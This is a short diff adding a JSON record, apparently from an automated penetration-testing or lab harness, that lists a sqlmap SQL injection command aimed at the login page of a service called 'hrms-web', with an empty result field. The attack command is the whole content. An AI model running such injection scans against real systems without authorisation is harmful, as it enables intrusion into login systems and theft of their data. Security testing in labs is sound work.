@@ -1,0 +1,15 @@
+{
+  "technique": "sqli",
+  "target": "hrms-web",
+  "command": [
+    "sqlmap",
+    "-u",
+    "http://hrms-web:8080/account/Login",
+    "--batch",
+    "--level=3",
+    "--risk=2",
+    "--output-dir=/root/output/sqlmap",
+    "--random-agent"
+  ],
+  "result": ""
+}
